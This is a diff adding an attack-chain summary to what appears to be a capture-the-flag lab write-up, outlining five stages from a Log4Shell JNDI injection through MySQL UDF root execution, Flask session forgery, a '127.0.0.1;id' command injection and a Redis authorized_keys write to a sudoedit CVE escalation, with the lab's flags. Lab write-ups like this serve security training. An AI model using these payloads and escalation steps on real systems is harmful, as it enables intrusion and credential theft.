@@ -43,6 +43,32 @@ Novellent is the vendor front behind Korivo, the decision engine steering the at
 | Orchestration | platform-api `192.168.50.10` | reached from DevOps | forged admin session → command injection → flag 4 + `REDIS_PW` |
 | Vault | vault `192.168.60.10` | reached from platform-api | Redis-as-root RDB write → SSH → sudoedit CVE → flag 5 |
 
+
+### Chain at a glance
+
+```text
+ [1] Edge  HR portal 10.3.2.167:8080   X-Api-Version logged via Log4j → ${jndi:ldap://…}
+      │  trustURLCodebase=true → socket class → webapp shell
+      ├─▶ Off Air_1  FLAG{l0g4sh3ll_r0de_th3_br0adcast}
+      │  /proc/self/environ → SPRING_DATASOURCE_URL + MYSQL_PASSWORD
+      ▼
+ [2] Production  prod-db 192.168.30.10   hrapp has FILE; mysqld runs as root
+      │  INTO DUMPFILE lib_mysqludf_sys_64.so → CREATE FUNCTION sys_exec → uid=0
+      ├─▶ Off Air_2  FLAG{mysqld_as_r00t_1s_a_bad_1d3a}
+      │  /var/backups/ci_backup.key
+      ▼
+ [3] DevOps  devops-git 192.168.40.10   Gitea 1.19.4 → deleted .env.prod still in history
+      ├─▶ Off Air_3  FLAG{git_h1st0ry_k33ps_th3_t00lkit}   + FLASK_SECRET_KEY
+      ▼
+ [4] Orchestration  platform-api 192.168.50.10:5000   forged Flask session → role=admin
+      │  ping -c 1 {host} with shell=True → 127.0.0.1;id
+      ├─▶ Off Air_4  FLAG{f0rg3d_th3_dec1s10n_3ngin3}   + REDIS_PW
+      ▼
+ [5] Vault  vault 192.168.60.10   Redis as root → RDB authorized_keys → ssh redis
+      │  sudoedit wildcard (CVE-2023-22809) → root ; manifest sets assembly order
+      └─▶ Off Air_5  FLAG{7a3f8c1e2b9d4f6a8e5c2d1f3b7a9e4c}
+```
+
 ## Flag ledger
 
 | Flag | Slot | Host / path |
